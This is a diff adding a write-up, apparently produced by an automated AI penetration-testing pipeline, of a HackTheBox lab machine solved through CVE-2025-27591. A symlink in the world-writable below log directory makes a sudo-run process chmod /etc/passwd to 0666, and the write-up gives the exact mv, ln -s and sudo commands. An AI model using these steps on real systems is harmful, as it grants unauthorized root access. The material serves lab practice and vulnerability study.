@@ -9,6 +9,48 @@
 
 ## Captured
 
-Blobs for this box live under `data/llm-blobs/` for the run active at the
-time; see the collector's `/api/health` run id. Placeholder: filled by the
-report step once the run is joined.
+- Collector LLM run `20261126T024001Z-8b01caa6` — 197 blobs referencing `10.129.138.7`.
+- ArTeX task `78`; local task DB status `done`; collector `dropped=0` recorded for the run.
+- Findings:
+
+  - **high** — CVE-2025-27591 — below symlink log-permission LPE (world-writable /var/log/below + sudo NOPASSWD below) (finding #149, `local-privilege-escalation`)
+
+## Evidence-backed expansion
+
+### Enumeration
+
+- Asset: outbound / 10.129.138.7, SSH (22/tcp). (finding #149)
+- Vulnerable components: /usr/bin/below (exact version not resolvable on the box — below --version is not a supported flag and dpkg -l | grep -i below returned nothing, so the binary is not package-managed/queryable; identification rests on the observed behavior matching … (finding #149)
+- Privilege boundary: sudoers rule for jacob: (ALL : ALL) NOPASSWD: <redacted> *, !/usr/bin/below --config*, !/usr/bin/below --debug*, !/usr/bin/below -d*. (finding #149)
+- Impacted file: /etc/passwd; any target writable by following the error_root.log symlink (e.g. /etc/shadow, /etc/sudoers — the latter two not exercised here). (finding #149)
+- Affected accounts: any user able to invoke sudo below (demonstrated with jacob, uid 1002). The directory being 0777 means any local user can plant the symlink; only sudoers membership is required to trigger the root chmod. (finding #149)
+
+### Attack path
+
+Listed by local ARTEX finding id; each recorded finding supplies its own enumeration scope, path, and reproduction detail.
+
+**Finding #149 (high, `local-privilege-escalation`) — CVE-2025-27591 — below symlink log-permission LPE (world-writable /var/log/below + sudo NOPASSWD below)**
+- **Attack path:** CVE-2025-27591: on host outbound (10.129.138.7) the log directory /var/log/below/ is mode 0777 (drwxrwxrwx root root) and the below log parser runs as root through a sudo rule ((ALL : ALL) NOPASSWD: <redacted> *). When below record starts it opens the per-user error log, follows a symlink placed in that world-writable directory, and calls chmod 0666 on the target. By replacing /var/log/below/error_root.log with a symlink to /etc/passwd, an unprivileged user (jacob, uid 1002) makes a root process set /etc/passwd to 0666, appends a UID-0 account, and reads /root/root.txt.
+- **Reproduction / commands:** (1) Back up the target: cp /etc/passwd /home/jacob/passwd.bak. (2) Replace the root error log with a symlink to /etc/passwd (rename first, since the file is root-owned; the directory is 0777 so this is allowed): mv /var/log/below/error_root.log /var/log/below/error_root.log.bak && ln -s /etc/passwd /var/log/below/error_root.log (3) Trigger the root-run parser so it follows the symlink and chmods the target: timeout 5 sudo /usr/bin/below record --interval-s 1 (4) Verify the permission change: stat -c "%a %U %s %n" /etc/passwd → 666 root 1840 /etc/passwd.
+
+### Privilege escalation
+
+- **Single recorded finding covers access and escalation (finding #149):** CVE-2025-27591 — below symlink log-permission LPE (world-writable /var/log/below + sudo NOPASSWD below) CVE-2025-27591: on host outbound (10.129.138.7) the log directory /var/log/below/ is mode 0777 (drwxrwxrwx root root) and the below log parser runs as root through a sudo rule ((ALL : ALL) …
+  - Impact/outcome detail: By replacing /var/log/below/error_root.log with a symlink to /etc/passwd, an unprivileged user (jacob, uid 1002) makes a root process set /etc/passwd to 0666, appends a UID-0 account, and reads /root/root.txt.
+
+### Outcome
+
+- Queue state `solved`; retired `true` (`notes/queue.json`, id 672).
+- Saved note metadata: user flag present (accepted); root flag present (accepted). Raw flag values remain in `flags.txt`.
+- Local ARTEX task DB: `tasks.id=78` has status `done`, completed `2026-11-26T23:54:11.14867+00:00`.
+- Findings recorded for this task: 1 (finding IDs #149).
+- Measured impact recorded in finding reports: #149: /etc/passwd permission changed 644 → 666 by a root-owned below process: 1 of 1 attempts with below record --interval-s 1 (the alternate trigger below dump system without --begin did 0 of 1, because it exits during argument parsing before the log path is initialized). Symlink …
+
+### Source references
+
+- Queue entry: `notes/queue.json` (id 672, slug `outbound-672`, state `solved`, retired `true`).
+- Task record: `data/tasks/78/` (2567 files; task name `HTB Outbound (10.129.138.7)`).
+- Local ARTEX task DB findings: #149.
+- Captured transcripts: `data/transcripts/conv-150.jsonl`, `data/transcripts/exp78-planner.jsonl`, `data/transcripts/exp78-worker-i1001.jsonl`, `data/transcripts/exp78-worker-i1002.jsonl`, `data/transcripts/exp78-worker-i1003.jsonl`, `data/transcripts/exp78-worker-i1004.jsonl`, `data/transcripts/exp78-worker-i1010.jsonl`, `data/transcripts/exp78-worker-i1011.jsonl`, `data/transcripts/exp78-worker-i1012.jsonl`, `data/transcripts/exp78-worker-i997.jsonl`.
+- Collector LLM blobs: run `20261126T024001Z-8b01caa6` — 197 blobs referencing `10.129.138.7`.
+- Historical ARTEX run log: `.work/logs/box-672.log` (main checkout).
